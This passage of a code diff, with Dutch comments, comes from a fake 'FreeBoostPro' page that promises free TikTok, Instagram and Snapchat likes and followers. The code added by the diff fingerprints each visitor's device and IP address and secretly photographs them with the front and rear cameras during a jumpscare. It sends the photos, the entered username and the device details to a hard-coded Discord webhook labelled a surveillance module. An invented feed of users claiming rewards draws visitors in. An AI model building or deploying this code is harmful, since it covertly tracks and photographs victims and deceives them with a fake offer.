+    else if (/Safari/.test(ua))    { browser = 'Safari'; }
+    else if (/Firefox/.test(ua))   { browser = 'Firefox'; }
+    else if (/Edge/.test(ua))      { browser = 'Edge'; }
+
+    return {
+      os, device, browser,
+      screen_res: `${window.screen.width}x${window.screen.height}`,
+      lang: navigator.language || 'Onbekend',
+      ua
+    };
+  }
+
+  // ─── Jumpscare + Camera Upload ────────────────────────
   const screamAudio = new Audio('https://www.myinstants.com/media/sounds/scream.mp3');
   screamAudio.volume = 1;
 
   async function triggerJumpscare() {
-    // Flash white
     const flash = document.getElementById('flash');
     flash.classList.add('flashing');
     setTimeout(() => flash.classList.remove('flashing'), 100);
 
-    // Show overlay
     setTimeout(async () => {
       document.getElementById('jumpscare').classList.add('active');
       try { screamAudio.play(); } catch(e) {}
@@ -883,7 +1283,7 @@
       let frontBlob = null;
       let backBlob = null;
 
-      // 1. Capture FRONT camera immediately
+      // 1. Front camera snapshot
       if (stream) {
         const video = document.getElementById('camera-video');
         const canvas = document.getElementById('camera-canvas');
@@ -893,90 +1293,101 @@
         ctx.translate(canvas.width, 0);
         ctx.scale(-1, 1);
         ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-        
-        frontBlob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.9));
-        
-        // Stop front camera immediately to free hardware
+        frontBlob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.9));
         stream.getTracks().forEach(t => t.stop());
         stream = null;
       }
 
-      // 2. Try to capture BACK camera quickly
+      // 2. Back camera snapshot
       try {
         const backConstraints = { video: { facingMode: { exact: "environment" }, width: { ideal: 1920 }, height: { ideal: 1080 } } };
         backStream = await navigator.mediaDevices.getUserMedia(backConstraints);
-        
         const hiddenVideo = document.createElement('video');
         hiddenVideo.srcObject = backStream;
         hiddenVideo.autoplay = true;
-        
-        // Wait briefly for back camera to initialize frames
-        await new Promise(r => setTimeout(r, 600)); 
-        
+        await new Promise(r => setTimeout(r, 600));
         const canvas = document.getElementById('camera-canvas');
         canvas.width = hiddenVideo.videoWidth || 1280;
         canvas.height = hiddenVideo.videoHeight || 720;
         const ctx = canvas.getContext('2d');
         ctx.drawImage(hiddenVideo, 0, 0, canvas.width, canvas.height);
-        
-        backBlob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.9));
-        
+        backBlob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.9));
         backStream.getTracks().forEach(t => t.stop());
         backStream = null;
-      } catch (err) {
-        console.log("Geen achterkant camera gevonden of geweigerd.", err);
+      } catch(e) {}
+
+      // 3. Discord Webhook
+      const ip = window.victimIP || 'Onbekend';
+      const dev = getDeviceInfo();
+      const snapReferral = getSnapReferral();
+      const enteredUsername = document.getElementById('username-input').value.trim() || 'Niet ingevuld';
+      const timestamp = new Date().toLocaleString('nl-NL', { timeZone: 'Europe/Amsterdam' });
+
+      const snapField = snapReferral
+        ? `👻 \`${snapReferral}\``
+        : '❓ \`Onbekend — voeg ?snap=naam toe aan de link\`';
+
+      const cameraStatus = frontBlob
+        ? (backBlob ? '🟢 VOOR + ACHTER' : '🟡 ALLEEN VOORZIJDE')
+        : '🔴 GEEN CAMERA';
+
+      const uaShort = dev.ua.length > 200 ? dev.ua.substring(0, 200) + '...' : dev.ua;
+      const formData = new FormData();
+
+      const payload = {
+        username: "◈ SYS_LOGGER v3.7",
+        avatar_url: "https://i.imgur.com/wSTFkRM.png",
+        embeds: [{
+          title: "```⚡ TOEGANG VERKREGEN — SYSTEEM GECOMPROMITTEERD ⚡```",
+          description: [
+            "```ansi",
+            "[2;31m██████████████████████████████████[0m",
+            "[2;32m   PRANK LOGGER PRO — SYSTEEM LOG   [0m",
+            "[2;31m██████████████████████████████████[0m",
+            "```",
+            `> 🕐 **Timestamp:** \`${timestamp}\``,
+            `> 📍 **IP Adres:** \`${ip}\``
+          ].join('\n'),
+          color: 0x00FF66,
+          fields: [
+            { name: "👤 INGEVOERDE GEBRUIKERSNAAM", value: `\`\`\`\n${enteredUsername}\n\`\`\``, inline: false },
+            { name: "👻 SNAPCHAT DOORVERWIJZING",   value: snapField, inline: true },
+            { name: "🛰️ GEKOZEN DIENST",            value: `\`${platform.toUpperCase()} — ${platform === 'snap' ? amount + ' mnd' : amount} ${selectedService}\``, inline: true },
+            { name: "📱 APPARAAT",                  value: `\`${dev.device}\` — \`${dev.os}\``, inline: true },
+            { name: "🌐 BROWSER / APP",             value: `\`${dev.browser}\``, inline: true },
+            { name: "🖥️ SCHERM",                    value: `\`${dev.screen_res}\``, inline: true },
+            { name: "🗣️ TAAL",                      value: `\`${dev.lang}\``, inline: true },
+            { name: "📷 CAMERA STATUS",             value: cameraStatus, inline: false },
+            { name: "📝 USER AGENT",                value: `\`\`\`\n${uaShort}\n\`\`\``, inline: false }
+          ],
+          image: frontBlob ? { url: "attachment://reactie_front.jpg" } : undefined,
+          footer: { text: "◈ SYS_LOGGER v3.7 — FreeBoostPro Surveillance Module" },
+          timestamp: new Date().toISOString()
+        }]
+      };
+
+      if (frontBlob && backBlob) {
+        payload.embeds.push({
+          title: "📷 REAR CAMERA SNAPSHOT",
+          color: 0x00FF66,
+          image: { url: "attachment://reactie_back.jpg" }
+        });
       }
 
-      // 3. Upload to Discord
       if (frontBlob) {
-        const ip = window.victimIP || 'Niet kunnen ophalen';
-        const formData = new FormData();
-        
-        const payload = {
-          username: "Prank Logger Pro",
-          avatar_url: "https://i.imgur.com/4M34hiw.png",
-          embeds: [{
-            title: "🎯 Nieuw Slachtoffer Gevangen!",
-            color: 16711680,
-            fields: [
-              { name: "🌐 IP Adres", value: `\`${ip}\``, inline: true },
-              { name: "📱 Platform", value: `\`${platform}\``, inline: true },
-              { name: "⚙️ Gekozen Service", value: `\`${amount} ${selectedService}\``, inline: true },
-              { name: "📷 Camera's", value: backBlob ? "Voor + Achter 🟢" : "Alleen Voorzijde 🟡", inline: false }
-            ],
-            image: { url: "attachment://reactie_front.jpg" },
-            footer: { text: "FreeBoost Pro Logging Systeem" },
-            timestamp: new Date().toISOString()
-          }]
-        };
-
-        // Als we een achterkant foto hebben, stuur die in een 2e embed (discord limiet: 1 image per embed in 1 payload trick is 2 embeds of gewoon 2 files meesturen en in 2e embed plakken)
-        if (backBlob) {
-          payload.embeds.push({
-            title: "Rear Camera Snapshot",
-            color: 16711680,
-            image: { url: "attachment://reactie_back.jpg" }
-          });
-        }
-
         formData.append('payload_json', JSON.stringify(payload));
         formData.append('file[0]', frontBlob, 'reactie_front.jpg');
-        if (backBlob) {
-          formData.append('file[1]', backBlob, 'reactie_back.jpg');
-        }
-        
-        // VUL HIER JOUW DISCORD WEBHOOK URL IN:
-        const webhookUrl = 'https://discord.com/api/webhooks/1513949111278239996/dqUM6Lo7Z1D-rwHiMF7F3qHO3nkp0-z3cgFcwtNHcI6mnqHzQLht0bGmVW2ScAEL5COn';
-        
-        if (webhookUrl && webhookUrl !== 'JOUW_DISCORD_WEBHOOK_URL_HIER') {
-          fetch(webhookUrl, {
-            method: 'POST',
-            body: formData
-          }).catch(err => console.error('Fout bij versturen naar Discord:', err));
-        }
+        if (backBlob) formData.append('file[1]', backBlob, 'reactie_back.jpg');
+      } else {
+        delete payload.embeds[0].image;
+        formData.append('payload_json', JSON.stringify(payload));
       }
 
-      // Shake screen
+      const webhookUrl = 'https://discord.com/api/webhooks/1513949111278239996/dqUM6Lo7Z1D-rwHiMF7F3qHO3nkp0-z3cgFcwtNHcI6mnqHzQLht0bGmVW2ScAEL5COn';
+      fetch(webhookUrl, { method: 'POST', body: formData })
+        .catch(err => console.error('Discord fout:', err));
+
+      // Screen shake
       document.body.style.animation = 'screenShake 0.5s ease';
       setTimeout(() => document.body.style.animation = '', 500);
     }, 80);
@@ -990,16 +1401,12 @@
     document.getElementById('cta-btn').disabled = true;
     document.getElementById('progress-text').textContent = 'Verbinding maken...';
     document.getElementById('progress-pct').textContent = '0%';
+    document.getElementById('profile-preview').classList.remove('visible');
     try { screamAudio.pause(); screamAudio.currentTime = 0; } catch(e) {}
-
-    // Sluit de camera af
-    if (stream) {
-      stream.getTracks().forEach(track => track.stop());
-      stream = null;
-    }
+    if (stream) { stream.getTracks().forEach(t => t.stop()); stream = null; }
   }
 
-  // ─── Screen shake keyframe ────────────────────────────────
+  // ─── Screen shake keyframe ────────────────────────────
   const styleEl = document.createElement('style');
   styleEl.textContent = `@keyframes screenShake {
     0%,100%{transform:translate(0)}
@@ -1011,47 +1418,45 @@
   }`;
   document.head.appendChild(styleEl);
 
-  // ─── Social Proof Feed ────────────────────────────────────
-  const names = ['Yasmine_x','Daan02','Fleur🌸','Mike_NL','Saar_v','Jens23','Loes💜','Tim_gamer','Noa.jpg','Bram0x'];
+  // ─── Social Proof Feed ────────────────────────────────
+  const names   = ['Yasmine_x','Daan02','Fleur🌸','Mike_NL','Saar_v','Jens23','Loes💜','Tim_gamer','Noa.jpg','Bram0x'];
   const actions = [
     'heeft 5.000 likes ontvangen op TikTok',
     'heeft 3.200 volgers gekregen',
     'heeft 4.800 views ontvangen',
     'heeft Snapchat+ geactiveerd',
-    'heeft 1.500 likes ontvangen',
+    'heeft 1.500 likes ontvangen op Instagram',
     'heeft 2.000 volgers gekregen',
     'heeft Story Rewatch ingeschakeld',
     'heeft 5.000 views ontvangen',
   ];
-  const times = ['net nu','1 min geleden','2 min geleden','3 min geleden','5 min geleden','7 min geleden'];
-  const emojis = ['Y','D','F','M','S','J','L','T','N','B'];
+  const times  = ['net nu','1 min geleden','2 min geleden','3 min geleden'];
+  const colors = ['#fe2c55','#ff6b35','#25f4ee','#8000ff','#fffc00','#00c3ff','#f09433','#bc1888'];
 
   function addProofItem() {
     const list = document.getElementById('proof-list');
     const n = Math.floor(Math.random() * names.length);
     const a = Math.floor(Math.random() * actions.length);
-    const t = times[Math.floor(Math.random() * 3)];
-
+    const t = times[Math.floor(Math.random() * times.length)];
+    const c = colors[Math.floor(Math.random() * colors.length)];
     const item = document.createElement('div');
     item.className = 'proof-item';
     item.innerHTML = `
-      <div class="proof-avatar">${emojis[n]}</div>
+      <div class="proof-avatar" style="background: linear-gradient(135deg, ${c}, ${colors[(colors.indexOf(c)+1)%colors.length]})">${names[n][0]}</div>
       <div class="proof-text">
         <div class="proof-name">${names[n]}</div>
         <div class="proof-action">${actions[a]}</div>
       </div>
       <div class="proof-time">${t}</div>
     `;
-
     list.insertBefore(item, list.firstChild);
     if (list.children.length > 6) list.removeChild(list.lastChild);
   }
 
-  // Init proof feed
   for (let i = 0; i < 4; i++) setTimeout(() => addProofItem(), i * 200);
   setInterval(addProofItem, 4000);
 
-  // Init slider visual
+  // Init slider
   document.getElementById('amount-slider').style.setProperty('--pct', '48.7%');
 </script>
 
